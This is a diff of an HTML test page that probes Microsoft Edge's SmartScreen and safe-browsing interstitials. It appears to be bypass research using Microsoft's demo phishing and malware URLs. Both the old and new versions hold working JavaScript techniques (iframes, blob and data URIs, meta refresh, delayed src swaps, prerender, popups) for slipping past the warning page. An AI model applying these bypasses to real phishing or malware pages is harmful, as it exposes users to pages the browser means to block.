@@ -3,74 +3,105 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Interstitial Bypass</title>
+<title>SmartScreen Iframe Test</title>
 <style>
 body{font-family:monospace;padding:10px;background:#111;color:#0f0}
 button{display:block;width:100%;margin:4px 0;padding:8px;background:#222;color:#0f0;border:1px solid #0f0;font-size:13px;text-align:left}
 h3{color:#ff0;margin:14px 0 4px}
-#log{background:#000;border:1px solid #333;padding:6px;margin-top:12px;max-height:200px;overflow-y:auto;font-size:11px;white-space:pre-wrap}
+iframe{width:100%;height:300px;border:2px solid #f00;margin:6px 0}
+#log{background:#000;border:1px solid #333;padding:6px;margin-top:10px;max-height:150px;overflow-y:auto;font-size:11px;white-space:pre-wrap}
 </style>
 </head>
 <body>
 
-<h2>Edge Interstitial Bypass</h2>
-<p>Bad URL: <input id="bad" value="https://testsafebrowsing.appspot.com/s/malware.html" style="width:95%;background:#222;color:#0f0;border:1px solid #333;padding:4px;font-family:monospace"></p>
+<h2>SmartScreen Self-Contradiction Test</h2>
+<p>Pastikan SmartScreen ON di Edge settings dulu.</p>
 
-<h3>Race</h3>
-<button onclick="race(50)">open bad → replace 50ms</button>
-<button onclick="race(200)">open bad → replace 200ms</button>
-<button onclick="race(1000)">open bad → replace 1000ms</button>
+<h3>1. Top-level (harus di-block)</h3>
+<button onclick="go('https://demo.smartscreen.msft.net/phishingpage.html')">direct navigate → msft phishing test</button>
+<button onclick="go('https://demo.smartscreen.msft.net/malwarepage.html')">direct navigate → msft malware test</button>
 
-<h3>History</h3>
-<button onclick="hist()">pushState → bad → back</button>
+<h3>2. Standard iframe (cek apakah di-block juga)</h3>
+<button onclick="ifr('https://demo.smartscreen.msft.net/phishingpage.html',false)">iframe → msft phishing</button>
+<button onclick="ifr('https://demo.smartscreen.msft.net/malwarepage.html',false)">iframe → msft malware</button>
 
-<h3>Iframe</h3>
-<button onclick="ifr(false)">iframe bad URL</button>
-<button onclick="ifr(true)">sandboxed iframe bad URL</button>
+<h3>3. Sandboxed iframe</h3>
+<button onclick="ifr('https://demo.smartscreen.msft.net/phishingpage.html',true)">sandboxed iframe → phishing</button>
+<button onclick="ifr('https://demo.smartscreen.msft.net/malwarepage.html',true)">sandboxed iframe → malware</button>
 
-<h3>Popup close</h3>
-<button onclick="popclose(100)">open bad → close 100ms</button>
-<button onclick="popclose(500)">open bad → close 500ms</button>
+<h3>4. Blob → iframe</h3>
+<button onclick="blobIfr('https://demo.smartscreen.msft.net/phishingpage.html')">blob iframe → phishing</button>
+<button onclick="blobIfr('https://demo.smartscreen.msft.net/malwarepage.html')">blob iframe → malware</button>
 
-<h3>Meta refresh</h3>
-<button onclick="meta()">popup meta refresh → bad</button>
+<h3>5. Delayed iframe src change</h3>
+<button onclick="delayIfr('https://demo.smartscreen.msft.net/phishingpage.html')">safe iframe → swap to phishing after 2s</button>
 
-<h3>Blob/Data chain</h3>
-<button onclick="blob()">blob → bad</button>
-<button onclick="data()">data URI → bad</button>
+<h3>6. Meta refresh inside iframe</h3>
+<button onclick="metaIfr('https://demo.smartscreen.msft.net/phishingpage.html')">iframe meta refresh → phishing</button>
 
-<h3>Prerender</h3>
-<button onclick="prerender()">speculation rules → bad</button>
-<button onclick="prefetch()">prefetch → bad</button>
+<h3>7. window.open from iframe</h3>
+<button onclick="ifrOpen('https://demo.smartscreen.msft.net/phishingpage.html')">iframe → window.open phishing</button>
 
-<h3>DOM read</h3>
-<button onclick="domread()">open bad → read interstitial DOM</button>
-
+<div id="frames"></div>
 <div id="log"></div>
 
 <script>
-var B=()=>document.getElementById('bad').value;
 var L=m=>{var d=document.getElementById('log');d.textContent=new Date().toTimeString().slice(0,8)+' '+m+'\n'+d.textContent};
+var FC=document.getElementById('frames');
 
-function race(ms){var w=window.open(B());setTimeout(()=>{try{w.location.replace('https://example.com');L('replaced @'+ms)}catch(e){L('ERR:'+e.message)}},ms)}
+function go(u){L('top-level: '+u);location.href=u}
 
-function hist(){history.pushState({},'','/safe');setTimeout(()=>location.href=B(),50);setTimeout(()=>history.back(),400)}
+function ifr(u,sb){
+    L((sb?'sandboxed ':'')+'iframe: '+u);
+    var f=document.createElement('iframe');
+    f.src=u;
+    if(sb)f.sandbox='allow-scripts allow-same-origin';
+    f.style.cssText='width:100%;height:300px;border:2px solid '+(sb?'#ff0':'#f00');
+    FC.appendChild(f);
+    f.onload=function(){L('iframe loaded (may or may not be blocked inside)')};
+    f.onerror=function(){L('iframe error')};
+}
 
-function ifr(sb){var f=document.createElement('iframe');f.src=B();if(sb)f.sandbox='allow-scripts';f.style='width:100%;height:150px;border:1px solid #f00';document.body.appendChild(f);L('iframe'+(sb?' sandboxed':''))}
+function blobIfr(u){
+    L('blob iframe → '+u);
+    var html='<html><body><script>location.href="'+u+'"<\/script></body></html>';
+    var b=new Blob([html],{type:'text/html'});
+    var bu=URL.createObjectURL(b);
+    var f=document.createElement('iframe');
+    f.src=bu;
+    f.style.cssText='width:100%;height:300px;border:2px solid #f0f';
+    FC.appendChild(f);
+}
 
-function popclose(ms){var w=window.open(B());setTimeout(()=>{try{w.close();L('closed @'+ms)}catch(e){L('ERR:'+e.message)}},ms)}
+function delayIfr(u){
+    L('delayed iframe swap → '+u);
+    var f=document.createElement('iframe');
+    f.src='https://example.com';
+    f.style.cssText='width:100%;height:300px;border:2px solid #0ff';
+    FC.appendChild(f);
+    setTimeout(function(){f.src=u;L('swapped to bad URL')},2000);
+}
 
-function meta(){var w=window.open('');w.document.write('<meta http-equiv="refresh" content="0;url='+B()+'">');w.document.close();L('meta refresh')}
+function metaIfr(u){
+    L('meta refresh iframe → '+u);
+    var html='<html><head><meta http-equiv="refresh" content="0;url='+u+'"></head><body>redirecting...</body></html>';
+    var b=new Blob([html],{type:'text/html'});
+    var f=document.createElement('iframe');
+    f.src=URL.createObjectURL(b);
+    f.style.cssText='width:100%;height:300px;border:2px solid #fa0';
+    FC.appendChild(f);
+}
 
-function blob(){var b=new Blob(['<script>location.href="'+B()+'"<\/script>'],{type:'text/html'});window.open(URL.createObjectURL(b));L('blob')}
-
-function data(){window.open('data:text/html,<script>location.href="'+B()+'"<\/script>');L('data uri')}
-
-function prerender(){var s=document.createElement('script');s.type='speculationrules';s.textContent=JSON.stringify({prerender:[{source:'list',urls:[B()]}]});document.head.appendChild(s);setTimeout(()=>location.href=B(),1000);L('prerender')}
-
-function prefetch(){var l=document.createElement('link');l.rel='prefetch';l.href=B();document.head.appendChild(l);setTimeout(()=>location.href=B(),1000);L('prefetch')}
-
-function domread(){var w=window.open(B());setTimeout(()=>{try{L('DOM: '+w.document.body.innerText.slice(0,200))}catch(e){L('ERR:'+e.message)}},2000)}
+function ifrOpen(u){
+    L('iframe window.open → '+u);
+    var html='<html><body><script>window.open("'+u+'")<\/script></body></html>';
+    var b=new Blob([html],{type:'text/html'});
+    var f=document.createElement('iframe');
+    f.sandbox='allow-scripts allow-popups';
+    f.src=URL.createObjectURL(b);
+    f.style.cssText='width:100%;height:100px;border:2px solid #aaf';
+    FC.appendChild(f);
+}
 </script>
 </body>
 </html>
